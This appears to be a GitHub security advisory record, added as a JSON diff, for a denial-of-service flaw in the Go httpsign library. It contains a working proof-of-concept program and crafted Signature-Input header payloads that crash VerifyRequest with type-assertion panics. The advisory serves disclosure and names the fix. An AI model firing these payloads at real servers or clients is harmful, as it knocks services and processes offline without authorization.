@@ -1,0 +1,58 @@
+{
+  "id": "GHSA-6wwm-chj6-h3p2",
+  "modified": "2026-12-09T19:45:04.860483108Z",
+  "published": "2026-12-09T19:24:51Z",
+  "aliases": [
+    "CVE-2026-73859"
+  ],
+  "summary": "httpsign: Remote unauthenticated panic in VerifyRequest/VerifyResponse via crafted Signature-Input component parameters",
+  "details": "### Summary\n`httpsign` parses the client-supplied `Signature-Input` header as an RFC 8941 inner list and later iterates the attacker's component list to build the signature base. Several `field` accessors (`associatedRequest`, `structuredField`, `binarySequence`, `trailer`, `optional`) perform unchecked `v.(bool)` type assertions on component parameters. Because RFC 8941 permits any bare-item type as a parameter value, a single crafted component such as `\"x\";req=1` causes an `interface conversion` panic inside `VerifyRequest`/`VerifyResponse` before any cryptographic check is reached. A remote, unauthenticated attacker can crash any process that calls these functions outside a panic-recovering goroutine — including the library's own `Client`.\n\n### Details\n**Affected versions:** `\u003c= v0.5.1` (latest at time of writing).\n\n`verifyMessage` receives the parsed attacker-controlled component list in `psiSig.fields` and passes it directly to `generateSignatureBase` after only a coverage check (`contains`, which uses the safe comma-ok `field.name()`) and outer-parameter policy checks:\n\n`signatures.go` (around lines 648–662):\n```go\nfunc verifyMessage(config VerifyConfig, verifier Verifier, message, assocMessage *parsedMessage,\n    fields Fields, wantSigRaw []byte, psiSig *psiSignature) (string, error) {\n    filtered := filterOptionalFields(fields, message, assocMessage)\n    if !(psiSig.fields.contains(\u0026filtered)) {\n        return \"\", fmt.Errorf(\"actual signature does not cover all required fields\")\n    }\n    err := applyVerificationPolicy(*message, psiSig, config)\n    ...\n    signatureBase, err := generateSignatureBase(message, assocMessage, psiSig.fields, psiSig.origSigParams)\n```\n\n`generateSignatureBase` then calls `c.associatedRequest()` on every attacker-supplied component (`signatures.go` line ~117), and `generateFieldValues` calls `f.structuredField()`, `f.binarySequence()`, `f.trailer()` on header components (`signatures.go` line ~150). These accessors are defined in `fields.go` (lines 214–237) and all assert `bool` without a comma-ok:\n\n```go\nfunc (f field) structuredField() bool {\n    v, ok := f.Params.Get(\"sf\")\n    return ok \u0026\u0026 v.(bool)\n}\n\nfunc (f field) binarySequence() bool {\n    v, ok := f.Params.Get(\"bs\")\n    return ok \u0026\u0026 v.(bool)\n}\n\nfunc (f field) trailer() bool {\n    v, ok := f.Params.Get(\"tr\")\n    return ok \u0026\u0026 v.(bool)\n}\n\nfunc (f field) optional() bool {\n    v, ok := f.Params.Get(\"optional\")\n    return ok \u0026\u0026 v.(bool)\n}\n\nfunc (f field) associatedRequest() bool {\n    v, ok := f.Params.Get(\"req\")\n    return ok \u0026\u0026 v.(bool)\n}\n```\n\n`parseSignatureInput` (`signatures.go` lines 874–902) uses `httpsfv.UnmarshalDictionary`, which faithfully decodes any RFC 8941 bare-item — integer, string, token, byte-sequence — as the parameter value. Nothing on the verify path validates the parameter types before the assertions fire. (`applyFieldConstraints` exists but is only called from the sign path.)\n\n**Data flow to panic:**\n1. Attacker sends `Signature-Input: sig1=(\"@method\" \"x\";req=1);created=\u003cnow\u003e` and any `Signature: sig1=:AAAA:`.\n2. `extractSignatureFields` → `parseSignatureInput` decodes the inner list; the second item is stored as a `field` whose `req` param has value `int64(1)`.\n3. `psiSig.fields.contains(\u0026filtered)` passes because the verifier's required components (e.g. `\"@method\"`) are present.\n4. `applyVerificationPolicy` passes because `created` is fresh (default policy).\n5. `generateSignatureBase` iterates `psiSig.fields`; on the second item it calls `c.associatedRequest()` → `v.(bool)` on `int64(1)` → **panic: interface conversion: interface {} is int64, not bool**.\n\nThe panic occurs before `verifySignature`, so no key knowledge is required.\n\nNote: earlier versions of the library additionally panicked on non-string component *values* (e.g. an integer item `123`) via `headerName()`/`dictHeader()`. Those were hardened with comma-ok assertions, but the boolean-flag accessors listed above were not, so the same vulnerability class remains reachable in v0.5.1.\n\n### PoC\n```\ngo mod init poc\ngo get github.com/yaronf/httpsign@v0.5.1\ngo run .\n```\n\n```go\npackage main\n\nimport (\n        \"bytes\"\n        \"fmt\"\n        \"net/http\"\n        \"runtime/debug\"\n        \"time\"\n\n        \"github.com/yaronf/httpsign\"\n)\n\nfunc main() {\n        key := bytes.Repeat([]byte(\"k\"), 64)\n        verifier, err := httpsign.NewHMACSHA256Verifier(key, nil,\n                httpsign.Headers(\"@method\")) // require @method to be covered (typical)\n        if err != nil {\n                panic(err)\n        }\n\n        now := time.Now().Unix()\n\n        vectors := []struct {\n                name  string\n                sigIn string\n        }{\n                {\n                        \"non-bool 'req' param -\u003e associatedRequest() v.(bool) panic\",\n                        fmt.Sprintf(`sig1=(\"@method\" \"x\";req=1);created=%d`, now),\n                },\n                {\n                        \"non-bool 'sf' param -\u003e structuredField() v.(bool) panic\",\n                        fmt.Sprintf(`sig1=(\"@method\" \"host\";sf=\"y\");created=%d`, now),\n                },\n                {\n                        \"non-bool 'bs' param -\u003e binarySequence() v.(bool) panic\",\n                        fmt.Sprintf(`sig1=(\"@method\" \"host\";bs=0);created=%d`, now),\n                },\n                {\n                        \"non-bool 'tr' param -\u003e trailer() v.(bool) panic\",\n                        fmt.Sprintf(`sig1=(\"@method\" \"host\";tr=*x*);created=%d`, now),\n                },\n        }\n\n        for _, v := range vectors {\n                req, _ := http.NewRequest(\"GET\", \"http://example.com/\", nil)\n                req.Header.Set(\"Host\", \"example.com\")\n                req.Header.Set(\"Signature-Input\", v.sigIn)\n                req.Header.Set(\"Signature\", \"sig1=:QUFBQQ==:\") // never reaches crypto verify\n\n                fmt.Printf(\"--- vector: %s\\n\", v.name)\n                fmt.Printf(\"    Signature-Input: %s\\n\", v.sigIn)\n                func() {\n                        defer func() {\n                                if r := recover(); r != nil {\n                                        fmt.Printf(\"    PANIC: %v\\n\", r)\n                                        _ = debug.Stack()\n                                }\n                        }()\n                        err := httpsign.VerifyRequest(\"sig1\", *verifier, req)\n                        fmt.Printf(\"    no panic; err=%v\\n\", err)\n                }()\n        }\n}\n```\n\nExpected output (v0.5.1):\n```\n--- vector: non-bool 'req' param -\u003e associatedRequest() v.(bool) panic\n    Signature-Input: sig1=(\"@method\" \"x\";req=1);created=1783103995\n    PANIC: interface conversion: interface {} is int64, not bool\n--- vector: non-bool 'sf' param -\u003e structuredField() v.(bool) panic\n    Signature-Input: sig1=(\"@method\" \"host\";sf=\"y\");created=1783103995\n    PANIC: interface conversion: interface {} is string, not bool\n--- vector: non-bool 'bs' param -\u003e binarySequence() v.(bool) panic\n    Signature-Input: sig1=(\"@method\" \"host\";bs=0);created=1783103995\n    PANIC: interface conversion: interface {} is int64, not bool\n--- vector: non-bool 'tr' param -\u003e trailer() v.(bool) panic\n    Signature-Input: sig1=(\"@method\" \"host\";tr=*x*);created=1783103995\n    PANIC: interface conversion: interface {} is httpsfv.Token, not bool\n```\n\n### Impact\nAny application that verifies HTTP Message Signatures with this library is affected:\n\n- **Server side** (`VerifyRequest`, `WrapHandler` in `handler.go`): a single unauthenticated HTTP request triggers the panic. Under `net/http`'s default server the panic is recovered per-connection, resulting in an abrupt connection reset and a stack trace logged to stderr on every request (log-flooding / degraded service). Any deployment that calls `VerifyRequest` outside `net/http`'s per-request recovery — custom servers, gRPC/Connect interceptors, message-queue consumers, CLI verifiers — will terminate the process.\n- **Client side** (`Client.Do` → `verifyClientResponse` → `VerifyResponse`, `client.go` line ~96): there is no `recover()`, so a malicious or compromised upstream server can crash the client process outright with a single crafted response.\n\nPreconditions are minimal: the attacker only needs to know (or guess) the signature label and include the verifier's required components alongside the poison component with a fresh `created` timestamp. No signing key or valid signature is required, since the panic fires before `verifySignature`.\n\n**Suggested fix:** use the two-value form for every type assertion in `fields.go` (`v, ok := p.(bool); return ok \u0026\u0026 v`), matching the pattern already applied to `headerName()`/`dictHeader()`/`queryParam()`.",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "Go",
+        "name": "github.com/yaronf/httpsign",
+        "purl": "pkg:golang/github.com/yaronf/httpsign"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "0.5.2"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "last_known_affected_version_range": "\u003c= 0.5.1",
+        "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-6wwm-chj6-h3p2/GHSA-6wwm-chj6-h3p2.json"
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/yaronf/httpsign/security/advisories/GHSA-6wwm-chj6-h3p2"
+    },
+    {
+      "type": "ADVISORY",
+      "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-73859"
+    },
+    {
+      "type": "WEB",
+      "url": "https://github.com/yaronf/httpsign/commit/55dde1a28a1b9d2fc9334f6c93d8e30cee2ac0de"
+    },
+    {
+      "type": "PACKAGE",
+      "url": "https://github.com/yaronf/httpsign"
+    },
+    {
+      "type": "WEB",
+      "url": "https://github.com/yaronf/httpsign/releases/tag/v0.5.2"
+    }
+  ]
+}
